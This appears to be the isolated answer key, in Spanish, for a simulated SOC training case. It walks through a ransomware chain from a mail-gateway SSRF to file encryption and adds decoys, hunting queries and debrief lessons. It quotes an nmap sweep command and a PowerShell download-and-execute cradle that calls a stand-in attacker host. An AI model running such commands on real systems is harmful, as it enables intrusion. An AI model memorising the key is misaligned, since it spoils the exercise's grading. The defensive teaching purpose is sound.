@@ -1,0 +1,359 @@
+# SC-006 — clave de respuesta
+#
+# 🔒 ARCHIVO AISLADO (SPEC §4.2 / scenarios/ISOLATION.md)
+# Es la corrección completa del caso: veredicto, cadena, alcance y
+# lecciones. Solo la lee el orquestador y el evaluador. El alumno la
+# ve recién al cerrar el caso (debrief).
+#
+# Formato: engine/evaluator/scoring.py (docstring) + agents/evaluator.md.
+
+verdict: true_positive
+
+# ── La cadena, paso a paso ────────────────────────────────────────────
+# Cada paso agrupa los eventos marcados con ese chain_step. `evidence`
+# lleva el evento ancla; `evidence_pattern` el prefijo de todos los
+# eventos del paso (scoring.py lo usa de fallback cuando la lista no
+# alcanza). `attck` es la UNIÓN de las técnicas de los eventos del paso.
+chain:
+  - step: 1
+    phase: Explotación del servicio expuesto (Initial Access)
+    attck: [T1190]
+    summary: >-
+      La API de la appliance de correo ejecuta una petición saliente
+      controlada por el atacante (SSRF) bajo el usuario www-data.
+    detail: >-
+      A las 14:21:56 el proceso mailgate-api (pid 8710) lanzó un bash que
+      invocó curl contra el panel externo del producto (evt-0100); tres
+      segundos después, el mismo shell apuntó curl a un destino interno
+      (10.10.0.7:8080/gate/status, evt-0101). El usuario www-data —
+      cuenta de servicio del daemon de correo— nunca abre shells: esa
+      línea de comandos es la SSRF convertida en requestor controlado
+      por el atacante a través de la funcionalidad de chequeo de
+      conexiones del relay. La técnica es T1190: explotación de una
+      aplicación expuesta, sin phishing ni vector de usuario.
+    evidence: [evt-0100]
+    evidence_pattern: "evt-01"
+
+  - step: 2
+    phase: Descubrimiento de red interno (Discovery)
+    attck: [T1046]
+    summary: >-
+      nmap barre 10.10.0.0/16 completo desde el gateway: 46
+      conexiones SYN a destinos y puertos distintos en poco más de
+      cuatro minutos.
+    detail: >-
+      Desde el mismo shell (bash pid 1194, usuario www-data) corrió
+      `nmap -sT -Pn -p 1-65535 --open 10.10.0.0/16` (evt-0200 a
+      evt-0245). El tráfico es inconfundible: bytes_sent crecientes
+      por conexión (handshake TCP a puertos de 22, 3389, 5985, 1433,
+      3306, 5432, 8080, 9200, 27017, 6379…), destinos en toda la malla
+      10.10.x.x y un puerto por conexión, patrón de scanner y no de
+      cliente real. El último paquete (evt-0245, 14:26:41) coincide
+      con el ts de la alerta ALERT-38: la ráfaga es lo que vio el
+      monitoreo de red. Nota defensiva: los 10.10.x.x escaneados
+      incluyen a la víctima final (10.10.2.5) y a SRV-03 (10.10.5.3).
+    evidence: [evt-0200]
+    evidence_pattern: "evt-02"
+
+  - step: 3
+    phase: Ejecución de código en el host alcanzado (Execution)
+    attck: [T1059.001]
+    summary: >-
+      SRV-03 ejecuta PowerShell con línea codificada bajo la cuenta del
+      servicio de SQL Server, derivada del proceso sqlservr.exe.
+    detail: >-
+      A las 14:27:02, sobre SRV-03, sqlservr.exe (pid 2800) spawns
+      powershell.exe con `-nop -w hidden -enc` (evt-0300). El usuario
+      es NT SERVICE\MSSQLSERVER: la sesión del motor de base de datos
+      quedó como contexto de ejecución — consistente con un
+      movimiento lateral previo por el alcance del escaneo (el
+      intento de SMB/445 contra FIN-PC-05 aparece en el paso 5). El
+      payload decodificado es IEX (New-Object
+      WebClient).DownloadString('https://node-update-cdn.net/dl/cf9bn77x'):
+      descarga y ejecución en memoria (T1059.001, PowerShell).
+    evidence: [evt-0300]
+    evidence_pattern: "evt-03"
+
+  - step: 4
+    phase: Adquisición de herramientas (Command and Control)
+    attck: [T1105]
+    summary: >-
+      El binario del ransomware baja de un CDN legítimo-mirage y se
+      materializa en disco en SRV-03.
+    detail: >-
+      Tres eventos encadenados en 6 segundos: resolución A de
+      node-update-cdn.net a 203.0.113.86 (evt-0400), conexión saliente
+      TCP/443 al mismo destino (evt-0401) y creación de
+      C:\ProgramData\Microsoft\Windows\NetCache\syncagent.exe (evt-0402)
+      con sha256 887c4889…15ac016c2. El nombre imita un agente de
+      sincronización y la ruta es de escritura sin firma; la URL
+      domina el patrón /dl/<archivo> típico de CDN de descargas.
+      T1105: transferencia de herramientas hacia la fase de impacto.
+    evidence: [evt-0400]
+    evidence_pattern: "evt-04"
+
+  - step: 5
+    phase: Movimiento lateral (Lateral Movement)
+    attck: [T1021.002]
+    summary: >-
+      SRV-03 llega a FIN-PC-05 por SMB y deja/lanza el mismo binario
+      allí con el hash del paso anterior.
+    detail: >-
+      A las 14:28:02 el mismo contexto de powershell (pid 4704 bajo
+      sqlservr.exe) abre TCP/445 contra FIN-PC-05 —10.10.2.5—
+      (evt-0500). Siete segundos después aparece
+      C:\Windows\Temp\wininitupd.exe en la víctima con sha256 887c4889…
+      idéntico al de NetCache\syncagent.exe (evt-0501, cuenta
+      ACME\svc_sql) y a las 14:28:14 svchost.exe (pid 1028) lo ejecuta
+      como `--service --silent` bajo ACME\v.acosta (evt-0502). El
+      pivot por hash es la prueba de que ambos hosts recibieron el
+      mismo artefacto; T1021.002: Remote Services vía SMB.
+    evidence: [evt-0500]
+    evidence_pattern: "evt-05"
+
+  - step: 6
+    phase: Impacto y evasión de defensas (Impact + Defense Evasion)
+    attck: [T1562.001, T1486]
+    summary: >-
+      wininitupd.exe agrega una excepción de firewall y cifra los
+      documentos financieros dejando el rescate.
+    detail: >-
+      A las 14:29:01 el binario escribe en
+      HKLM\SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\StandardProfile\AuthorizedApplications\List\C:\Windows\Temp\wininitupd.exe
+      habilitándose como aplicación autorizada (evt-0600, T1562.001 —
+      impedir las herramientas de defensa/control). Entre 14:29:47 y
+      14:30:59 crea tres archivos con extensión .acmelock en
+      C:\Users\v.acosta\Documents\Finance (evt-0601 a evt-0603) y el
+      ransom note LEEME.txt en el escritorio (evt-0604): T1486, datos
+      cifrados por impacto. Los sha256 de los .acmelock son distintos
+      entre sí (cifrado por archivo) y comparten el del binario.
+    evidence: [evt-0600]
+    evidence_pattern: "evt-06"
+
+# ── Cobertura ATT&CK (7 técnicas / 6 pasos) ──────────────────────────
+attck_coverage:
+  - {id: T1190, evidence: [evt-0100, evt-0101]}
+  - {id: T1046, evidence: [evt-0200, evt-0245]}
+  - {id: T1059.001, evidence: [evt-0300]}
+  - {id: T1105, evidence: [evt-0400, evt-0402]}
+  - {id: T1021.002, evidence: [evt-0500, evt-0502]}
+  - {id: T1562.001, evidence: [evt-0600]}
+  - {id: T1486, evidence: [evt-0601, evt-0604]}
+
+# ── Alcance real ──────────────────────────────────────────────────────
+scope:
+  hosts_compromised: [mail-gw01, SRV-03, FIN-PC-05]
+  accounts_compromised:
+    - www-data                      # mail-gw01 — contexto de la SSRF/scan
+    - NT SERVICE\MSSQLSERVER        # SRV-03 — sesión de sqlservr.exe
+    - ACME\svc_sql                  # FIN-PC-05 — entrega del binario
+    - ACME\v.acosta                 # FIN-PC-05 — sesión donde cifró
+  commonly_missed:
+    - what: La ráfaga contra la red interna salió toda del mismo
+        origen y del mismo proceso — agrupar por host emisor.
+      why: >-
+        Una alerta de "múltiples destinos" no dice de dónde viene;
+        el alumno mira eventos sueltos en vez de agregar por origen.
+      consequence: >-
+        Se reporta "hubo escaneo" sin atribuirlo al gateway ni a
+        www-data, y se pierde el vínculo con la SSRF del paso 1 — el
+        host que se contuvo queda mal identificado.
+      query_that_finds_it:
+        kql: 'DeviceNetworkEvents | where DeviceName == "mail-gw01" | where RemoteIP startswith "10." | summarize count() by RemoteIP'
+        spl: 'index=endpoint sourcetype="sysmon:linux" host="mail-gw01" DestinationIp="10*" | stats count by DestinationIp'
+
+    - what: La extensión .acmelock aparece en FIN-PC-05 — el cifrado
+        activo, no el escaneo, es el impacto real.
+      why: >-
+        El estudiante se queda en la alerta de red (fase temprana) y
+        no registra file_create con sufijo nuevo en los hosts
+        alcanzados.
+      consequence: >-
+        El informe declara "reconocimiento" cuando ya hubo cifrado
+        de datos: se subestima la severidad y el SLA de respuesta.
+      query_that_finds_it:
+        kql: 'DeviceFileEvents | where DeviceName == "FIN-PC-05" | where FileName endswith ".acmelock"'
+        spl: 'index=endpoint sourcetype="Sysmon:FileCreate" host="FIN-PC-05" TargetFilename="*Documents\Finance*"'
+
+    - what: En SRV-03 todo corrió bajo la cuenta del servicio de SQL
+        Server, no bajo un usuario interactivo.
+      why: >-
+        Se busca quién "logueó" en el servidor y no se filtra por
+        AccountName; la sesión de servicio pasa desapercibida.
+      consequence: >-
+        No se rotan las credenciales del servicio ni se revisa el
+        motor de base de datos como punto de pivote, dejando el mismo
+        vector abierto para el atacante.
+      query_that_finds_it:
+        kql: 'DeviceProcessEvents | where DeviceName == "SRV-03" | where AccountName contains "MSSQLSERVER"'
+        spl: 'index=endpoint sourcetype="Sysmon:ProcessCreate" host="SRV-03" User="*MSSQLSERVER*"'
+
+    - what: El shell de www-data en mail-gw01 aparece ANTES de la
+        ráfaga — la causa está en el propio gateway.
+      why: >-
+        Al concentrarse en los hosts destino, se ignora que el origen
+        es un daemon que nunca genera shells interactivos.
+      consequence: >-
+        El incidente se trata como "escaneo externo" y el appliance
+        vulnerable sigue expuesto: reinfección garantizada.
+      query_that_finds_it:
+        kql: 'DeviceProcessEvents | where DeviceName == "mail-gw01" | where AccountName == "www-data"'
+        spl: 'index=endpoint sourcetype="sysmon:linux" host="mail-gw01" User="www-data"'
+
+# ── Señuelos (elementos benignos que parecen del ataque) ──────────────
+decoys:
+  - what: 8 sesiones plink.exe desde SRV-03 a hosts internos en puertos
+      22/3389/5985/445/9100 (15:01–15:08).
+    count: 8
+    why_benign: >-
+      Administración batch con clave SSH (-batch -i id_ed25519) del
+      runbook de IT: una a la vez, llave fija, destinos de la flota.
+      Sin proceso padre sospechoso ni binario descargado.
+    lesson: >-
+      Conexiones SSH/WinRM internas no son lateral movement per se;
+      pid padre + método de autenticación + regularidad las separan
+      del nmap del paso 2 (un SYN por destino, sin sesión).
+
+  - what: 8 scripts powershell.exe -File C:\Scripts\sync_NN.ps1 apuntando
+      a 10.10.5.3 (SRV-03) en 9100/1433/445.
+    count: 8
+    why_benign: >-
+      Tareas programadas de sincronización con destino fijo y parámetro
+      -Target explícito; horarios repartidos en todo el día, no en
+      ráfaga.
+    lesson: >-
+      "PowerShell + IP interna + puerto sensible" es el patrón naïve
+      por excelencia: sin cmdline codificada ni parent inesperado no
+      hay ejecución ofensiva (el paso 3 sí usa -enc y nace de
+      sqlservr.exe).
+
+  - what: 12 claves Run legítimas (Teams, OneDrive, GoogleUpdate,
+      SecurityHealth) en equipos de la flota.
+    count: 12
+    why_benign: >-
+      Son de software con firma y rutas de programa; el usuario y la
+      key son los esperados para autoarranque.
+    lesson: >-
+      Registro en Run ≠ persistencia maliciosa: firma del binario y
+      ruta determinan la lectura. El registro malicioso de este caso
+      (paso 6) está en el firewall, no en Run.
+
+  - what: 4 eventos benignos de FIN-PC-05 antes del ataque (2 temp de
+      Word, 1 chrome a kb.acme.local y su consulta DNS, 10:20–10:41).
+    count: 4
+    why_benign: >-
+      Actividad de la víctima usuaria en horario laboral: Office
+      escribiendo ~DF….tmp y navegación al knowledge base interno.
+    lesson: >-
+      El host comprometido NO está limpio ni sucio por defecto: los
+      eventos previos sitúan la línea de tiempo y evitan marcar al
+      usuario como "ya comprometida a las 10:20".
+
+  - what: evt-0003 — sincronización LDAP rutinaria del relay de correo
+      a 10.10.5.2:389 (14:15:44), minutos antes de la ráfaga.
+    count: 1
+    why_benign: >-
+      El servicio de sync de directorios de la appliance contacta al
+      controlador de dominio por 389 con el proceso esperado
+      (postfix/master, usuario mailsync) y bytes bajos.
+    lesson: >-
+      Es exactamente la conexión interna legítima que dispara las
+      reglas naïve de "cualquier 10.*": distinguir el rol del origen
+      (sync de directorio vs nmap) es el corazón del caso.
+
+  - what: 161 consultas DNS A rutinarias de la flota ese día, ninguna
+      con respuesta en 10.x.
+    count: 161
+    why_benign: >-
+      Resolución normal de nombres externos (MX de socios, SaaS,
+      CDNs) con respuestas en rangos públicos.
+    lesson: >-
+      En este dataset sólo la cadena resuelve a internos: el DNS
+      benigno no debe confundirse con el callback del paso 4, que sí
+      resuelve a 203.0.113.86 y luego conecta por 443.
+
+# ── Decisión esperada del analista ───────────────────────────────────
+expected_decisions:
+  escalation:
+    should_escalate: true
+    triggers:
+      - Tres hosts comprometidos en dos roles distintos (gateway de
+        correo, servidor de base de datos, puesto financiero).
+      - Cifrado de datos con extensión nueva y ransom note en el
+        escritorio — impacto real, no solo reconocimiento.
+      - Ejecución bajo cuenta de servicio y PowerShell con línea
+        codificada — indicio de compromiso de credenciales.
+      - El binario del impacto coincide por hash en dos hosts — es la
+        misma cadena de entrega.
+      - CVE del producto en el catálogo KEV con remediation due
+        vencido — el activo sigue expuesto hasta que se parchea.
+    not_triggers:
+      - La ráfaga sola, sin verificación de impacto, no alcanza para
+        declarar ransomware — pero sí para contener el origen.
+      - Los señuelos (plink de IT, sync LDAP, scripts de sync, claves
+        Run) no son evidencia de compromiso ni motivo de escala.
+      - Escaneo identificado pero sin host emisor no define alcance —
+        el alcance se declara con hosts y cuentas.
+
+# ── Técnicas ATT&CK ausentes (para no sobreafirmar) ──────────────────
+attck_not_evidenced:
+  - id: T1566
+    why: >-
+      No hay phishing ni adjunto: el vector es la API expuesta del
+      producto (T1190). Ningún evento de correo entrante con
+      adjunto o enlace clicado sostiene esta técnica.
+  - id: T1490
+    why: >-
+      No se observan sombras de volumen ni borrado del VSS; el
+      impacto modelado es cifrado de archivos (T1486), no supresión
+      de recuperación.
+  - id: T1041
+    why: >-
+      No hay exfiltración por canal C2: la única transferencia
+      saliente grande es la descarga ENTRADA del binario (T1105). El
+      "dato que pudo salir" queda como hipótesis a verificar, no
+      como hecho.
+  - id: T1021.001
+    why: >-
+      El lateral movement evidenciado es SMB/445 contra la víctima
+      (T1021.002); no hay sesión RDP ni escritorio remoto en la
+      cadena ni en el ruido.
+
+# ── Notas de modelado ─────────────────────────────────────────────────
+modeling_notes: >-
+  El tipo file_delete sigue planeado (reservado para un caso posterior);
+  por eso la cadena NO incluye borrados y el cifrado se modela solo con
+  file_create de la extensión cifrada + el ransom note. El mecanismo de
+  llegada a SRV-03 (paso 3) se deja sin evento de red intermedio: es un
+  gap documentado y deliberado — el escaneo del paso 2 lo vuelve
+  plausible y el pid 2800 de sqlservr.exe fija el contexto. Siete
+  técnicas caben en seis pasos porque el paso 6 combina T1562.001
+  (defensa) y T1486 (impacto); por eso attck es lista por evento y se
+  compara la unión por paso. evt-0101 comparte sha256 con los curl
+  benignos del baseline porque es el mismo binario del sistema
+  invocado desde el contexto comprometido — el indicio es el padre
+  (mailgate-api), no el hash.
+
+# ── Takeaways del debrief (se muestran al cerrar el caso) ────────────
+debrief_takeaways:
+  - >-
+    Un appliance de "solo red" también es un endpoint: si su API hace
+    peticiones salientes por cuenta ajena, el SSRF se convierte en
+    capacidad de tocar la red interna con su identidad.
+  - >-
+    La regla que mira "cualquier conexión interna" no distingue el
+    sync de directorio de un nmap: anclar el análisis al rol del
+    origen y a la dispersión de puertos es lo que separa señal de
+    ruido — y lo que hizo la diferencia entre 0 y cientos de FP.
+  - >-
+    El hash es el pivot más rápido entre hosts: el mismo binario en el
+    servidor y en el puesto financiero convierte dos alertas sueltas
+    en una sola cadena de entrega.
+  - >-
+    Contener el gateway no contiene el incidente: después del escaneo
+    vinieron ejecución, lateral movement e impacto en dos hosts más.
+    El alcance se declara con hosts y cuentas, no con la alerta inicial.
+  - >-
+    Una CVE en el catálogo KEV con remediation due vencido es un
+    hallazgo de remediación URGENTE: la causa raíz sigue expuesta
+    hasta que IT parchea, pase o no lo que vino después.
